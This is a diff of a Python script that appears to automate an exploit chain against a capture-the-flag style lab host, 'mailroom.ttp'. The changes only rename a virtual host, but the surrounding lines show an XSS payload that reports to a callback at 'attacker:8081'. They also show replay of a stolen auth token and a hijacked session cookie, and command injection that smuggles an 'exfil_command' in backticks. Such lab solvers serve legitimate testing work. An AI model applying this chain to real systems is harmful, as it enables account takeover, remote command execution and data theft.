@@ -221,13 +221,13 @@ def main():
     assert repository.json().get("full_name") == "matthew/staffroom", repository.text
     staff_external = requests.get(
         base + "/",
-        headers={"Host": "staff-review-panel.mailroom.ttp"},
+        headers={"Host": "rev.mailroom.ttp"},
         timeout=20,
     )
     assert staff_external.status_code == 403, staff_external.status_code
     print("[PASS] Gitea is publicly reachable; staff review panel rejects external clients")
 
-    endpoint = "http://staff-review-panel.mailroom.ttp/auth.php"
+    endpoint = "http://rev.mailroom.ttp/auth.php"
     callback_url = "http://attacker:8081/callback"
     script = (
         "<script>(async function(){"
@@ -280,7 +280,7 @@ def main():
     login = ssh_command(
         ssh,
         "curl -sS -i -H "
-        + shlex.quote("Host: staff-review-panel.mailroom.ttp")
+        + shlex.quote("Host: rev.mailroom.ttp")
         + " "
         + shlex.quote("http://127.0.0.1/auth.php?token=" + token),
     )
@@ -296,7 +296,7 @@ def main():
     injected = chr(96) + exfil_command + chr(96)
     inspect_request = (
         "curl -sS -H "
-        + shlex.quote("Host: staff-review-panel.mailroom.ttp")
+        + shlex.quote("Host: rev.mailroom.ttp")
         + " -H "
         + shlex.quote("Cookie: PHPSESSID=" + session_cookie)
         + " --data-urlencode "
@@ -321,7 +321,7 @@ def main():
     web_injected = chr(96) + web_check + chr(96)
     web_request = (
         "curl -sS -H "
-        + shlex.quote("Host: staff-review-panel.mailroom.ttp")
+        + shlex.quote("Host: rev.mailroom.ttp")
         + " -H "
         + shlex.quote("Cookie: PHPSESSID=" + session_cookie)
         + " --data-urlencode "
